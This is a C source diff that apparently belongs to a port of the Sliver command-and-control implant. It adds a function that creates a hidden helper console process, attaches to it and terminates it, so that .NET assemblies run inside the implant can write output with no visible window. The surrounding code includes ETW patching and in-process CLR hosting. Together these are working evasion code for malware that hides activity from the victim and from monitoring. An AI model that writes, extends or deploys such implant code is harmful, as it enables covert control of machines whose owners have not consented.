@@ -112,6 +112,43 @@ static void patch_etw(void) {
   }
 }
 
+/* .NET Console only writes when the process has a console (go-clr: "if it doesn't there will be no
+ * output to capture"). AllocConsole in a GUI-subsystem Release implant pops a console window for a
+ * moment. Instead run a tiny hidden helper with its own console (CREATE_NEW_CONSOLE + SW_HIDE),
+ * AttachConsole to it and terminate the helper; the console stays attached to us, invisible. */
+static void ensure_hidden_console(void) {
+  STARTUPINFOA si;
+  PROCESS_INFORMATION pi;
+
+  if (GetConsoleWindow() != 0) {
+    return;
+  }
+  memset(&si, 0, sizeof(si));
+  memset(&pi, 0, sizeof(pi));
+  si.cb = sizeof(si);
+  si.dwFlags = STARTF_USESHOWWINDOW;
+  si.wShowWindow = SW_HIDE;
+  {
+    char cmd[] = "cmd.exe /c ping -n 120 127.0.0.1 >nul";
+    if (CreateProcessA(NULL, cmd, NULL, NULL, FALSE, CREATE_NEW_CONSOLE, NULL, NULL, &si, &pi)) {
+      Sleep(150);
+      (void)AttachConsole(pi.dwProcessId);
+      (void)TerminateProcess(pi.hProcess, 0);
+      (void)CloseHandle(pi.hThread);
+      (void)CloseHandle(pi.hProcess);
+      if (GetConsoleWindow() != 0) {
+        (void)ShowWindow(GetConsoleWindow(), SW_HIDE);
+        return;
+      }
+    }
+  }
+  /* Fallback: allocate a console the go-clr way (may flash once). */
+  (void)AllocConsole();
+  if (GetConsoleWindow() != 0) {
+    (void)ShowWindow(GetConsoleWindow(), SW_HIDE);
+  }
+}
+
 /* Once: get ICorRuntimeHost, start it and redirect STDOUT/STDERR to pipes. */
 static int ensure_clr(const char *runtime, sliver_buf_t *err) {
   HMODULE mscoree;
@@ -183,9 +220,8 @@ static int ensure_clr(const char *runtime, sliver_buf_t *err) {
     }
   }
 
-  /* Redirect STDOUT/STDERR to pipes. No AllocConsole: in a GUI-subsystem Release implant that pops a
-   * console window on the first call (go-clr allocates one). .NET Console.Out treats a non-console
-   * handle as redirected and writes to STD_OUTPUT_HANDLE, so the pipes alone are enough. */
+  /* Redirect STDOUT/STDERR to pipes (hidden console first: .NET Console needs one to write at all). */
+  ensure_hidden_console();
   {
     SECURITY_ATTRIBUTES sa;
     memset(&sa, 0, sizeof(sa));
